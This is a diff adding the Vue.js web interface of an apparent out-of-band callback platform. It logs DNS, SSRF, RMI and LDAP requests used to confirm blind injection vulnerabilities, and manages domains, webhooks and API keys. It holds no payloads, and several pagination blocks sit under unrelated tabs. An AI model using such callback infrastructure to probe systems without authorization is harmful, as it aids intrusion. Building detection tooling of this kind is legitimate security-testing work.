+                                <span class="page-info">第 {{ pagination.rmi.page }} / {{ pagination.rmi.totalPages }} 页</span>
+                                <button @click="nextPage('rmi')" :disabled="pagination.rmi.page >= pagination.rmi.totalPages" class="btn-pagination">下一页</button>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- LDAP页面 -->
+            <div v-if="activeTab === 'ldap'" class="content-section">
+                <div class="protocol-header">
+                    <h2>🔍 LDAP 监控</h2>
+                    <div class="random-url-display">
+                        <div class="url-card">
+                            <h4>LDAP 测试地址</h4>
+                            <div class="url-display">
+                                <input type="text" class="url-input" :value="randomPrefixes.urls ? randomPrefixes.urls.ldap : ''" readonly>
+                                <button @click="copyToClipboard(randomPrefixes.urls ? randomPrefixes.urls.ldap : '')" class="btn-copy">复制</button>
+                            </div>
+                            <p class="url-description">用于LDAP注入漏洞测试的地址</p>
+                        </div>
+                        <button @click="loadRandomPrefixes" class="btn btn-primary">🔄 刷新地址</button>
+                    </div>
+                </div>
+                
+                <div class="records-section">
+                    <div class="section-header">
+                        <h3>LDAP 查询记录</h3>
+                        <button @click="clearLDAPRecords" class="btn btn-danger">🗑️ 清空记录</button>
+                    </div>
+                    <div class="table-container">
+                        <table class="modern-table">
+                            <thead>
+                                <tr>
+                                    <th>基础对象</th>
+                                    <th>客户端IP</th>
+                                    <th>过滤器</th>
+                                    <th>IP位置</th>
+                                    <th>查询时间</th>
+                                </tr>
+                            </thead>
+                            <tbody>
+                                <tr v-if="!ldapRecords || ldapRecords.length === 0">
+                                    <td colspan="5" class="no-data">暂无LDAP查询记录</td>
+                                </tr>
+                                <tr v-for="record in ldapRecords" :key="record.id">
+                                    <td class="subdomain">{{ record.base_object }}</td>
+                                    <td class="ip-address">{{ record.client_ip }}</td>
+                                    <td>{{ record.filter }}</td>
+                                    <td>{{ record.ip_location }}</td>
+                                    <td>{{ formatTime(record.created_at) }}</td>
+                                </tr>
+                            </tbody>
+                        </table>
+                        
+                        <!-- LDAP记录分页组件 -->
+                        <div class="pagination-container" v-if="pagination.ldap.total > 0">
+                            <div class="pagination-info">
+                                显示第 {{ (pagination.ldap.page - 1) * pagination.ldap.pageSize + 1 }} - 
+                                {{ Math.min(pagination.ldap.page * pagination.ldap.pageSize, pagination.ldap.total) }} 条，
+                                共 {{ pagination.ldap.total }} 条记录
+                            </div>
+                            <div class="pagination-controls">
+                                <select v-model="pagination.ldap.pageSize" @change="changePageSize('ldap', pagination.ldap.pageSize)" class="page-size-select">
+                                    <option value="10">10条/页</option>
+                                    <option value="20">20条/页</option>
+                                    <option value="50">50条/页</option>
+                                    <option value="100">100条/页</option>
+                                </select>
+                                <button @click="prevPage('ldap')" :disabled="pagination.ldap.page <= 1" class="btn-pagination">上一页</button>
+                                <span class="page-info">第 {{ pagination.ldap.page }} / {{ pagination.ldap.totalPages }} 页</span>
+                                <button @click="nextPage('ldap')" :disabled="pagination.ldap.page >= pagination.ldap.totalPages" class="btn-pagination">下一页</button>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- 管理页面 -->
+            <div v-if="activeTab === 'admin'" class="content-section">
+                <!-- 子标签页 -->
+                <div class="sub-tab-container">
+                    <button class="tab-button" :class="{active: activeSubTab === 'domains'}" @click="switchSubTab('domains')">
+                        🌐 域名管理
+                    </button>
+                    <button class="tab-button" :class="{active: activeSubTab === 'records'}" @click="switchSubTab('records')">
+                        📝 记录配置
+                    </button>
+                    <button class="tab-button" :class="{active: activeSubTab === 'defaults'}" @click="switchSubTab('defaults')">
+                        ⚙️ 默认解析
+                    </button>
+                    <button class="tab-button" :class="{active: activeSubTab === 'notifications'}" @click="switchSubTab('notifications')">
+                        🔔 消息提醒
+                    </button>
+                    <button class="tab-button" :class="{active: activeSubTab === 'apikeys'}" @click="switchSubTab('apikeys')">
+                        🔑 API Key
+                    </button>
+                    <button class="tab-button" :class="{active: activeSubTab === 'multiprotocol'}" @click="switchSubTab('multiprotocol')">
+                        🌐 多协议配置
+                    </button>
+                    <button class="tab-button" :class="{active: activeSubTab === 'logs'}" @click="switchSubTab('logs')">
+                        📋 系统日志
+                </button>
+            </div>
+
+            <!-- 域名管理 -->
+            <div v-if="activeSubTab === 'domains'" class="tab-content">
+                <h3>🌐 域名管理</h3>
+                <button @click="showAddDomainModal" class="btn btn-add">➕ 添加域名</button>
+                <table class="modern-table">
+                    <thead>
+                        <tr>
+                            <th>域名</th>
+                            <th>状态</th>
+                            <th>创建时间</th>
+                            <th>操作</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <tr v-for="domain in domains" :key="domain.id">
+                            <td>{{ domain.domain }}</td>
+                            <td>
+                                <span class="status-badge" :class="domain.enabled ? 'status-enabled' : 'status-disabled'">
+                                    {{ domain.enabled ? '启用' : '禁用' }}
+                                </span>
+                            </td>
+                            <td>{{ formatTime(domain.created_at) }}</td>
+                            <td>
+                                <div class="action-buttons">
+                                    <button @click="toggleDomainStatus(domain)" class="btn" :class="domain.enabled ? 'btn-danger' : 'btn-success'">
+                                        {{ domain.enabled ? '禁用' : '启用' }}
+                                    </button>
+                                    <button @click="deleteDomain(domain.id)" class="btn btn-danger">🗑️ 删除</button>
+                                </div>
+                            </td>
+                        </tr>
+                    </tbody>
+                </table>
+                
+            </div>
+
+            <!-- 记录配置 -->
+            <div v-if="activeSubTab === 'records'" class="tab-content">
+                <h3>📝 记录配置管理</h3>
+                <button @click="showAddRecordModal" class="btn btn-add">➕ 添加记录配置</button>
+                <table class="modern-table">
+                    <thead>
+                        <tr>
+                            <th>关联域名</th>
+                            <th>子域名</th>
+                            <th>记录类型</th>
+                            <th>记录值</th>
+                            <th>TTL</th>
+                            <th>默认配置</th>
+                            <th>操作</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <tr v-for="record in recordConfigs" :key="record.id">
+                            <td>{{ record.domain || '全局' }}</td>
+                            <td>{{ record.subdomain }}</td>
+                            <td>{{ record.record_type }}</td>
+                            <td>{{ record.record_value }}</td>
+                            <td>{{ record.ttl }}</td>
+                            <td>
+                                <span v-if="record.is_default" class="badge badge-success">是</span>
+                                <span v-else class="badge badge-secondary">否</span>
+                            </td>
+                            <td>
+                                <div class="action-buttons">
+                                    <button @click="editRecord(record)" class="btn btn-edit">✏️ 编辑</button>
+                                    <button @click="deleteRecord(record.id)" class="btn btn-danger">🗑️ 删除</button>
+                                </div>
+                            </td>
+                        </tr>
+                    </tbody>
+                </table>
+                
+                <!-- SSRF日志分页 -->
+                <div class="pagination-container" v-if="pagination.ssrf.total > 0">
+                    <div class="pagination-info">
+                        显示第 {{ (pagination.ssrf.page - 1) * pagination.ssrf.pageSize + 1 }} - 
+                        {{ Math.min(pagination.ssrf.page * pagination.ssrf.pageSize, pagination.ssrf.total) }} 条，
+                        共 {{ pagination.ssrf.total }} 条记录
+                    </div>
+                    <div class="pagination-controls">
+                        <select v-model="pagination.ssrf.pageSize" @change="changePageSize('ssrf', pagination.ssrf.pageSize)" class="page-size-select">
+                            <option value="10">10条/页</option>
+                            <option value="20">20条/页</option>
+                            <option value="50">50条/页</option>
+                            <option value="100">100条/页</option>
+                        </select>
+                        <button @click="prevPage('ssrf')" :disabled="pagination.ssrf.page <= 1" class="btn-pagination">上一页</button>
+                        <span class="page-info">第 {{ pagination.ssrf.page }} / {{ pagination.ssrf.totalPages }} 页</span>
+                        <button @click="nextPage('ssrf')" :disabled="pagination.ssrf.page >= pagination.ssrf.totalPages" class="btn-pagination">下一页</button>
+                    </div>
+                </div>
+            </div>
+
+            <!-- 默认解析配置 -->
+            <div v-if="activeSubTab === 'defaults'" class="tab-content">
+                <h3>⚙️ 默认解析配置</h3>
+                <button @click="showAddDefaultConfigModal" class="btn btn-add">➕ 添加默认配置</button>
+                <table class="modern-table">
+                    <thead>
+                        <tr>
+                            <th>关联域名</th>
+                            <th>记录类型</th>
+                            <th>记录值</th>
+                            <th>TTL</th>
+                            <th>状态</th>
+                            <th>创建时间</th>
+                            <th>操作</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <tr v-for="config in defaultConfigs" :key="config.id">
+                            <td>{{ config.domain || '全局' }}</td>
+                            <td>{{ config.record_type }}</td>
+                            <td>{{ config.record_value }}</td>
+                            <td>{{ config.ttl }}</td>
+                            <td>
+                                <span class="status-badge" :class="config.enabled ? 'status-enabled' : 'status-disabled'">
+                                    {{ config.enabled ? '启用' : '禁用' }}
+                                </span>
+                            </td>
+                            <td>{{ formatTime(config.created_at) }}</td>
+                            <td>
+                                <div class="action-buttons">
+                                    <button @click="editDefaultConfig(config)" class="btn btn-edit">✏️ 编辑</button>
+                                    <button @click="deleteDefaultConfig(config.id)" class="btn btn-danger">🗑️ 删除</button>
+                                </div>
+                            </td>
+                        </tr>
+                    </tbody>
+                </table>
+                
+                <!-- RMI日志分页 -->
+                <div class="pagination-container" v-if="pagination.rmi.total > 0">
+                    <div class="pagination-info">
+                        显示第 {{ (pagination.rmi.page - 1) * pagination.rmi.pageSize + 1 }} - 
+                        {{ Math.min(pagination.rmi.page * pagination.rmi.pageSize, pagination.rmi.total) }} 条，
+                        共 {{ pagination.rmi.total }} 条记录
+                    </div>
+                    <div class="pagination-controls">
+                        <select v-model="pagination.rmi.pageSize" @change="changePageSize('rmi', pagination.rmi.pageSize)" class="page-size-select">
+                            <option value="10">10条/页</option>
+                            <option value="20">20条/页</option>
+                            <option value="50">50条/页</option>
+                            <option value="100">100条/页</option>
+                        </select>
+                        <button @click="prevPage('rmi')" :disabled="pagination.rmi.page <= 1" class="btn-pagination">上一页</button>
+                        <span class="page-info">第 {{ pagination.rmi.page }} / {{ pagination.rmi.totalPages }} 页</span>
+                        <button @click="nextPage('rmi')" :disabled="pagination.rmi.page >= pagination.rmi.totalPages" class="btn-pagination">下一页</button>
+                    </div>
+                </div>
+            </div>
+
+            <!-- 消息提醒 -->
+            <div v-if="activeSubTab === 'notifications'" class="tab-content">
+                <h3>🔔 消息提醒配置</h3>
+                <button @click="showAddNotificationModal" class="btn btn-add">➕ 添加通知配置</button>
+                <table class="modern-table">
+                    <thead>
+                        <tr>
+                            <th>配置名称</th>
+                            <th>通知类型</th>
+                            <th>Webhook地址</th>
+                            <th>发送域名</th>
+                            <th>检查间隔(秒)</th>
+                            <th>状态</th>
+                            <th>创建时间</th>
+                            <th>操作</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <tr v-for="notification in notifications" :key="notification.id">
+                            <td>{{ notification.name }}</td>
+                            <td>
+                                <span class="type-badge" :class="'type-' + notification.type">
+                                    {{ getTypeDisplayName(notification.type) }}
+                                </span>
+                            </td>
+                            <td>{{ notification.webhook_url.substring(0, 50) }}{{ notification.webhook_url.length > 50 ? '...' : '' }}</td>
+                            <td>{{ notificationDomainText(notification) }}</td>
+                            <td>{{ notification.check_interval || 5 }}</td>
+                            <td>
+                                <span class="status-badge" :class="notification.enabled ? 'status-enabled' : 'status-disabled'">
+                                    {{ notification.enabled ? '启用' : '禁用' }}
+                                </span>
+                            </td>
+                            <td>{{ formatTime(notification.created_at) }}</td>
+                            <td>
+                                <div class="action-buttons">
+                                    <button @click="editNotification(notification)" class="btn btn-edit">✏️ 编辑</button>
+                                    <button @click="deleteNotification(notification.id)" class="btn btn-danger">🗑️ 删除</button>
+                                </div>
+                            </td>
+                        </tr>
+                    </tbody>
+                </table>
+                
+                <!-- LDAP日志分页 -->
+                <div class="pagination-container" v-if="pagination.ldap.total > 0">
+                    <div class="pagination-info">
+                        显示第 {{ (pagination.ldap.page - 1) * pagination.ldap.pageSize + 1 }} - 
+                        {{ Math.min(pagination.ldap.page * pagination.ldap.pageSize, pagination.ldap.total) }} 条，
+                        共 {{ pagination.ldap.total }} 条记录
+                    </div>
+                    <div class="pagination-controls">
+                        <select v-model="pagination.ldap.pageSize" @change="changePageSize('ldap', pagination.ldap.pageSize)" class="page-size-select">
+                            <option value="10">10条/页</option>
+                            <option value="20">20条/页</option>
+                            <option value="50">50条/页</option>
+                            <option value="100">100条/页</option>
+                        </select>
+                        <button @click="prevPage('ldap')" :disabled="pagination.ldap.page <= 1" class="btn-pagination">上一页</button>
+                        <span class="page-info">第 {{ pagination.ldap.page }} / {{ pagination.ldap.totalPages }} 页</span>
+                        <button @click="nextPage('ldap')" :disabled="pagination.ldap.page >= pagination.ldap.totalPages" class="btn-pagination">下一页</button>
+                    </div>
+                </div>
+            </div>
+
+            <!-- API Key管理 -->
+            <div v-if="activeSubTab === 'apikeys'" class="tab-content">
+                <h3>🔑 API Key 管理</h3>
+                <div class="control-panel" style="display: flex; gap: 10px; align-items: end;">
+                    <div class="form-group" style="flex: 1; margin-bottom: 0;">
+                        <label>密钥名称:</label>
+                        <input type="text" v-model="apiKeyName" placeholder="例如：CI DNS回显检测">
+                    </div>
+                    <button @click="createAPIKey" class="btn btn-add">➕ 创建 API Key</button>
+                </div>
+
+                <div v-if="newAPIKey" style="margin: 16px 0; padding: 14px; border: 1px solid #f6ad55; background: #fffaf0; border-radius: 8px;">
+                    <strong>请立即复制，此密钥只显示一次：</strong>
+                    <div style="display: flex; gap: 8px; margin-top: 8px;">
+                        <input type="text" :value="newAPIKey" readonly style="font-family: monospace;">
+                        <button @click="copyAPIKey(newAPIKey)" class="btn btn-primary">复制</button>
+                    </div>
+                </div>
+
+                <table class="modern-table">
+                    <thead><tr><th>名称</th><th>前缀</th><th>状态</th><th>创建时间</th><th>最后使用</th><th>操作</th></tr></thead>
+                    <tbody>
+                        <tr v-if="apiKeys.length === 0"><td colspan="6" class="no-data">暂无 API Key</td></tr>
+                        <tr v-for="key in apiKeys" :key="key.id">
+                            <td>{{ key.name }}</td><td><code>{{ key.key_prefix }}</code></td>
+                            <td><span class="status-badge" :class="key.enabled ? 'status-enabled' : 'status-disabled'">{{ key.enabled ? '启用' : '禁用' }}</span></td>
+                            <td>{{ formatTime(key.created_at) }}</td><td>{{ key.last_used_at ? formatTime(key.last_used_at) : '从未使用' }}</td>
+                            <td><div class="action-buttons">
+                                <button @click="toggleAPIKey(key)" class="btn btn-edit">{{ key.enabled ? '禁用' : '启用' }}</button>
+                                <button @click="deleteAPIKey(key.id)" class="btn btn-danger">删除</button>
+                            </div></td>
+                        </tr>
+                    </tbody>
+                </table>
+
+                <div style="margin-top: 24px; padding: 18px; background: #f7fafc; border-radius: 8px; border: 1px solid #e2e8f0;">
+                    <h4>📖 DNS 回显 API 调用说明</h4>
+                    <p>此接口<strong>不受 Basic Auth 和 JWT 限制</strong>，只需要有效的 API Key。</p>
+                    <p><strong>接口：</strong><code>GET /api/v1/dns-records</code></p>
+                    <p><strong>请求头：</strong><code>X-API-Key: YOUR_API_KEY</code></p>
+                    <p><strong>参数：</strong><code>domain</code> 必填；<code>query</code> 可选，用于精确查询完整域名；<code>page</code>、<code>page_size</code> 可选。</p>
+                    <p><strong>curl 示例：</strong></p>
+                    <pre style="white-space: pre-wrap; word-break: break-all; background: #1a202c; color: #edf2f7; padding: 12px; border-radius: 6px;">curl -k -H "X-API-Key: YOUR_API_KEY" "{{ apiExampleURL() }}"</pre>
+                    <p style="color: #718096;">HTTPS 使用随机自签证书时，curl 测试可使用 <code>-k</code>；生产调用建议校验证书指纹。</p>
+                </div>
+            </div>
+
+            <!-- 多协议配置 -->
+            <div v-if="activeSubTab === 'multiprotocol'" class="tab-content">
+                <h3>🌐 多协议配置</h3>
+                <div style="margin-bottom: 20px;">
+                    <button @click="loadMultiProtocolConfig" class="btn btn-primary">🔄 刷新配置</button>
+                    <button @click="showMultiProtocolStatus" class="btn btn-secondary">📊 查看状态</button>
+                </div>
+                
+                <div class="form-group">
+                    <label style="display: flex; align-items: center; gap: 10px;">
+                        <input type="checkbox" v-model="multiProtocolConfig.enable" style="width: auto;">
+                        启用多协议服务
+                    </label>
+                    <small style="color: #666; font-size: 12px;">启用后将在指定端口监听SSRF、RMI、LDAP等协议请求</small>
+                </div>
+
+                <div class="form-group">
+                    <label>SSRF监听端口:</label>
+                    <input type="number" v-model="multiProtocolConfig.ssrf_port" placeholder="8001" min="1" max="65535">
+                    <small style="color: #666; font-size: 12px;">用于监听HTTP SSRF请求的端口</small>
+                </div>
+
+                <div class="form-group">
+                    <label>RMI监听端口:</label>
+                    <input type="number" v-model="multiProtocolConfig.rmi_port" placeholder="1099" min="1" max="65535">
+                    <small style="color: #666; font-size: 12px;">用于监听RMI连接请求的端口</small>
+                </div>
+
+                <div class="form-group">
+                    <label>LDAP监听端口:</label>
+                    <input type="number" v-model="multiProtocolConfig.ldap_port" placeholder="389" min="1" max="65535">
+                    <small style="color: #666; font-size: 12px;">用于监听LDAP查询请求的端口</small>
+                </div>
+
+                <div style="margin-top: 20px;">
+                    <button @click="saveMultiProtocolConfig" class="btn btn-add">💾 保存配置</button>
+                    <button @click="resetMultiProtocolConfig" class="btn btn-secondary">🔄 重置</button>
+                    <button @click="restartMultiProtocolServer" class="btn btn-warning" style="background-color: #ff9800; border-color: #ff9800;">🔄 重启多协议服务</button>
+                </div>
+
+                <!-- 配置状态显示 -->
+                <div v-if="multiProtocolStatus" style="margin-top: 30px; padding: 20px; background: #f8f9fa; border-radius: 8px;">
+                    <h4>📊 服务状态</h4>
+                    
+                    <!-- 总体状态 -->
+                    <div style="margin-top: 15px; padding: 15px; background: white; border-radius: 8px; border: 1px solid #e2e8f0;">
+                        <div style="display: flex; align-items: center; gap: 10px;">
+                            <strong>服务状态:</strong>
+                            <span :class="multiProtocolStatus.enabled ? 'status-enabled' : 'status-disabled'" class="status-badge">
+                                {{ multiProtocolStatus.enabled ? '已启用' : '已禁用' }}
+                            </span>
+                        </div>
+                        <div style="margin-top: 10px; color: #666;">
+                            {{ multiProtocolStatus.status }}
+                        </div>
+                    </div>
+
+                    <!-- 警告信息 -->
+                    <div v-if="multiProtocolStatus.warnings && multiProtocolStatus.warnings.length > 0" 
+                         style="margin-top: 15px; padding: 15px; background: #fff3cd; border: 1px solid #ffeaa7; border-radius: 8px;">
+                        <div style="display: flex; align-items: center; gap: 8px; color: #856404;">
+                            <span>⚠️</span>
+                            <strong>警告</strong>
+                        </div>
+                        <ul style="margin: 10px 0 0 0; padding-left: 20px; color: #856404;">
+                            <li v-for="warning in multiProtocolStatus.warnings" :key="warning">{{ warning }}</li>
+                        </ul>
+                    </div>
+
+                    <!-- 端口状态详情 -->
+                    <div v-if="multiProtocolStatus.port_status && multiProtocolStatus.port_status.length > 0" 
+                         style="margin-top: 15px;">
+                        <h5 style="margin-bottom: 10px;">🔌 端口状态详情</h5>
+                        <div style="display: grid; grid-template-columns: repeat(auto-fit, minmax(250px, 1fr)); gap: 15px;">
+                            <div v-for="port in multiProtocolStatus.port_status" :key="port.name" 
+                                 style="background: white; padding: 15px; border-radius: 8px; border: 1px solid #e2e8f0;">
+                                <div style="display: flex; justify-content: between; align-items: center; margin-bottom: 8px;">
+                                    <strong>{{ port.name }} 端口</strong>
+                                    <span :class="getPortStatusClass(port)" 
+                                          style="font-size: 12px; padding: 2px 8px; border-radius: 12px;">
+                                        {{ getPortStatusText(port) }}
+                                    </span>
+                                </div>
+                                <div style="color: #666; font-size: 14px;">
+                                    端口: {{ port.port }}
+                                </div>
+                                <div style="color: #666; font-size: 14px; margin-top: 4px;">
+                                    状态: {{ port.status }}
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- 基本端口信息（当没有详细状态时显示） -->
+                    <div v-else style="display: grid; grid-template-columns: repeat(auto-fit, minmax(200px, 1fr)); gap: 15px; margin-top: 15px;">
+                        <div style="background: white; padding: 15px; border-radius: 8px; border: 1px solid #e2e8f0;">
+                            <strong>SSRF端口:</strong> {{ multiProtocolStatus.ssrf_port }}
+                        </div>
+                        <div style="background: white; padding: 15px; border-radius: 8px; border: 1px solid #e2e8f0;">
+                            <strong>RMI端口:</strong> {{ multiProtocolStatus.rmi_port }}
+                        </div>
+                        <div style="background: white; padding: 15px; border-radius: 8px; border: 1px solid #e2e8f0;">
+                            <strong>LDAP端口:</strong> {{ multiProtocolStatus.ldap_port }}
+                        </div>
+                    </div>
+
+                    <!-- 注意事项 -->
+                    <div style="margin-top: 15px; padding: 10px; background: #e3f2fd; border: 1px solid #90caf9; border-radius: 4px;">
+                        <strong>💡 注意:</strong> {{ multiProtocolStatus.note }}
+                    </div>
+                </div>
+            </div>
+
+            <!-- 系统日志 -->
+            <div v-if="activeSubTab === 'logs'" class="tab-content">
+                <h3>📋 系统日志</h3>
+                
+                <!-- 日志子导航 -->
+                <div class="log-nav">
+                    <button class="tab-button" :class="{active: logTab === 'dns'}" @click="logTab = 'dns'">
+                        📊 DNS日志
+                    </button>
+                    <button class="tab-button" :class="{active: logTab === 'ssrf'}" @click="logTab = 'ssrf'">
+                        🌐 SSRF日志
+                    </button>
+                    <button class="tab-button" :class="{active: logTab === 'rmi'}" @click="logTab = 'rmi'">
+                        ☕ RMI日志
+                    </button>
+                    <button class="tab-button" :class="{active: logTab === 'ldap'}" @click="logTab = 'ldap'">
+                        🔍 LDAP日志
+                    </button>
+                </div>
+
+            <!-- DNS日志 -->
+            <div v-if="logTab === 'dns'" class="log-content">
+                <h3>📊 DNS查询日志</h3>
+                <div style="margin-bottom: 20px; display: flex; align-items: center; gap: 10px; flex-wrap: wrap;">
+                    <div class="domain-selector" style="display: flex; align-items: center; gap: 8px;">
+                        <label for="logDomainSelect">选择域名:</label>
+                        <select id="logDomainSelect" v-model="selectedDomain" @change="loadDnsRecords(1)">
+                            <option value="">全部</option>
+                            <option v-for="domain in availableDomains" :key="domain.domain" :value="domain.domain">{{ domain.domain }}</option>
+                        </select>
+                    </div>
+                    <button @click="loadDnsRecords" class="btn btn-primary">🔄 刷新</button>
+                    <button @click="clearDnsRecords" class="btn btn-danger">🗑️ 清空日志</button>
+                    <div style="margin-left: 20px; display: flex; align-items: center; gap: 10px;">
+                        <label style="display: flex; align-items: center; gap: 5px;">
+                            <input type="checkbox" v-model="autoRefresh.enabled" @change="toggleAutoRefresh()">
+                            自动刷新
+                        </label>
+                        <select v-model="autoRefresh.interval" @change="startAutoRefresh()" style="padding: 5px;">
+                            <option value="5">5秒</option>
+                            <option value="10">10秒</option>
+                            <option value="30">30秒</option>
+                            <option value="60">1分钟</option>
+                        </select>
+                    </div>
+                </div>
+                <table class="modern-table">
+                    <thead>
+                        <tr>
+                            <th>查询域名</th>
+                            <th>记录类型</th>
+                            <th>IP地址</th>
+                            <th>IP位置</th>
+                            <th>查询时间</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <tr v-for="record in dnsRecords" :key="record.id">
+                            <td>{{ record.query_name }}</td>
+                            <td>{{ record.query_type }}</td>
+                            <td>{{ record.client_ip }}</td>
+                            <td>{{ record.ip_location }}</td>
+                            <td>{{ formatTime(record.created_at) }}</td>
+                        </tr>
+                    </tbody>
+                </table>
+                <!-- DNS日志分页 -->
+                <div class="pagination-container" v-if="pagination.dns.total > 0">
+                    <div class="pagination-info">
+                        显示第 {{ (pagination.dns.page - 1) * pagination.dns.pageSize + 1 }} - 
+                        {{ Math.min(pagination.dns.page * pagination.dns.pageSize, pagination.dns.total) }} 条，
+                        共 {{ pagination.dns.total }} 条记录
+                    </div>
+                    <div class="pagination-controls">
+                        <select v-model="pagination.dns.pageSize" @change="changePageSize('dns', pagination.dns.pageSize)" class="page-size-select">
+                            <option value="10">10条/页</option>
+                            <option value="20">20条/页</option>
+                            <option value="50">50条/页</option>
+                            <option value="100">100条/页</option>
+                        </select>
+                        <button @click="prevPage('dns')" :disabled="pagination.dns.page <= 1" class="btn-pagination">上一页</button>
+                        <span class="page-info">第 {{ pagination.dns.page }} / {{ pagination.dns.totalPages }} 页</span>
+                        <button @click="nextPage('dns')" :disabled="pagination.dns.page >= pagination.dns.totalPages" class="btn-pagination">下一页</button>
+                    </div>
+                </div>
+            </div>
+
+            <!-- SSRF日志 -->
+            <div v-if="logTab === 'ssrf'" class="log-content">
+                <h3>🌐 SSRF请求日志</h3>
+                <div style="margin-bottom: 20px; display: flex; align-items: center; gap: 10px;">
+                    <button @click="loadSSRFRecords" class="btn btn-primary">🔄 刷新</button>
+                    <button @click="clearSSRFRecords" class="btn btn-danger">🗑️ 清空日志</button>
+                    <div style="margin-left: 20px; display: flex; align-items: center; gap: 10px;">
+                        <label style="display: flex; align-items: center; gap: 5px;">
+                            <input type="checkbox" v-model="autoRefresh.enabled" @change="toggleAutoRefresh()">
+                            自动刷新
+                        </label>
+                        <select v-model="autoRefresh.interval" @change="startAutoRefresh()" style="padding: 5px;">
+                            <option value="5">5秒</option>
+                            <option value="10">10秒</option>
+                            <option value="30">30秒</option>
+                            <option value="60">1分钟</option>
+                        </select>
+                    </div>
+                </div>
+                <table class="modern-table">
+                    <thead>
+                        <tr>
+                            <th>请求方法</th>
+                            <th>完整URL</th>
+                            <th>请求路径</th>
+                            <th>IP地址</th>
+                            <th>IP位置</th>
+                            <th>请求时间</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <tr v-for="record in ssrfRecords" :key="record.id">
+                            <td>{{ record.method }}</td>
+                            <td style="max-width: 300px; word-break: break-all;">{{ record.url }}</td>
+                            <td>{{ getPathFromUrl(record.url) }}</td>
+                            <td>{{ record.client_ip }}</td>
+                            <td>{{ record.ip_location }}</td>
+                            <td>{{ formatTime(record.created_at) }}</td>
+                        </tr>
+                    </tbody>
+                </table>
+            </div>
+
+            <!-- RMI日志 -->
+            <div v-if="logTab === 'rmi'" class="log-content">
+                <h3>☕ RMI连接日志</h3>
+                <div style="margin-bottom: 20px; display: flex; align-items: center; gap: 10px;">
+                    <button @click="loadRMIRecords" class="btn btn-primary">🔄 刷新</button>
+                    <button @click="clearRMIRecords" class="btn btn-danger">🗑️ 清空日志</button>
+                    <div style="margin-left: 20px; display: flex; align-items: center; gap: 10px;">
+                        <label style="display: flex; align-items: center; gap: 5px;">
+                            <input type="checkbox" v-model="autoRefresh.enabled" @change="toggleAutoRefresh()">
+                            自动刷新
+                        </label>
+                        <select v-model="autoRefresh.interval" @change="startAutoRefresh()" style="padding: 5px;">
+                            <option value="5">5秒</option>
+                            <option value="10">10秒</option>
+                            <option value="30">30秒</option>
+                            <option value="60">1分钟</option>
+                        </select>
+                    </div>
+                </div>
+                <table class="modern-table">
+                    <thead>
+                        <tr>
+                            <th>路径</th>
+                            <th>IP地址</th>
+                            <th>IP位置</th>
+                            <th>连接时间</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <tr v-for="record in rmiRecords" :key="record.id">
+                            <td>{{ record.path }}</td>
+                            <td>{{ record.client_ip }}</td>
+                            <td>{{ record.ip_location }}</td>
+                            <td>{{ formatTime(record.created_at) }}</td>
+                        </tr>
+                    </tbody>
+                </table>
+                <!-- RMI日志分页 -->
+                <div class="pagination-container" v-if="pagination.rmi.total > 0">
+                    <div class="pagination-info">
+                        显示第 {{ (pagination.rmi.page - 1) * pagination.rmi.pageSize + 1 }} - 
+                        {{ Math.min(pagination.rmi.page * pagination.rmi.pageSize, pagination.rmi.total) }} 条，
+                        共 {{ pagination.rmi.total }} 条记录
+                    </div>
+                    <div class="pagination-controls">
+                        <select v-model="pagination.rmi.pageSize" @change="changePageSize('rmi', pagination.rmi.pageSize)" class="page-size-select">
+                            <option value="10">10条/页</option>
+                            <option value="20">20条/页</option>
+                            <option value="50">50条/页</option>
+                            <option value="100">100条/页</option>
+                        </select>
+                        <button @click="prevPage('rmi')" :disabled="pagination.rmi.page <= 1" class="btn-pagination">上一页</button>
+                        <span class="page-info">第 {{ pagination.rmi.page }} / {{ pagination.rmi.totalPages }} 页</span>
+                        <button @click="nextPage('rmi')" :disabled="pagination.rmi.page >= pagination.rmi.totalPages" class="btn-pagination">下一页</button>
+                    </div>
+                </div>
+            </div>
+
+            <!-- LDAP日志 -->
+            <div v-if="logTab === 'ldap'" class="log-content">
+                <h3>🔍 LDAP查询日志</h3>
+                <div style="margin-bottom: 20px; display: flex; align-items: center; gap: 10px;">
+                    <button @click="loadLDAPRecords" class="btn btn-primary">🔄 刷新</button>
+                    <button @click="clearLDAPRecords" class="btn btn-danger">🗑️ 清空日志</button>
+                    <div style="margin-left: 20px; display: flex; align-items: center; gap: 10px;">
+                        <label style="display: flex; align-items: center; gap: 5px;">
+                            <input type="checkbox" v-model="autoRefresh.enabled" @change="toggleAutoRefresh()">
+                            自动刷新
+                        </label>
+                        <select v-model="autoRefresh.interval" @change="startAutoRefresh()" style="padding: 5px;">
+                            <option value="5">5秒</option>
+                            <option value="10">10秒</option>
+                            <option value="30">30秒</option>
+                            <option value="60">1分钟</option>
+                        </select>
+                    </div>
+                </div>
+                <table class="modern-table">
+                    <thead>
+                        <tr>
+                            <th>基础对象</th>
+                            <th>过滤器</th>
+                            <th>属性</th>
+                            <th>IP地址</th>
+                            <th>IP位置</th>
+                            <th>查询时间</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <tr v-for="record in ldapRecords" :key="record.id">
+                            <td>{{ record.base_object }}</td>
+                            <td>{{ record.filter }}</td>
+                            <td>{{ record.attributes }}</td>
+                            <td>{{ record.client_ip }}</td>
+                            <td>{{ record.ip_location }}</td>
+                            <td>{{ formatTime(record.created_at) }}</td>
+                        </tr>
+                    </tbody>
+                </table>
+            </div>
+            </div>
+        </div>
+
+        <!-- 添加域名模态框 -->
+        <div id="addDomainModal" class="modal">
+            <div class="modal-content">
+                <span class="close" @click="closeAddDomainModal">&times;</span>
+                <h3>添加域名</h3>
+                <div class="form-group">
+                    <label>域名:</label>
+                    <input type="text" v-model="newDomain.domain" placeholder="例如: example.com">
+                </div>
+                <div class="modal-buttons">
+                    <button @click="addDomain" class="btn btn-modal-save">✅ 添加</button>
+                    <button @click="closeAddDomainModal" class="btn btn-modal-cancel">❌ 取消</button>
+                </div>
